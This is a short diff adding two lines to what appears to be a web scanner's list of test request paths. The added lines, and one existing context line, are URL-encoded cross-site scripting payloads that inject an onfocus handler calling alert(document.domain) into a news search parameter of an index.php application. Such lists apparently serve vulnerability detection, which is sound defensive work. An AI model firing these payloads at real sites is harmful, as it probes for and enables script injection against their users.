@@ -849,3 +849,5 @@
 /?file=__new__{{randstr}}%27-alert(document.domain)-%27
 :4040/jobs/?\
 /{{js_bundle}}
+/index.php?nv=news&op=search&q=%2525252522autofocus%252525252Fonfocus%252525253D%2525252522alert(document.domain)
+/index.php?nv=news&op=search&q=%252522autofocus%25252Fonfocus%25253D%252522alert(document.domain)
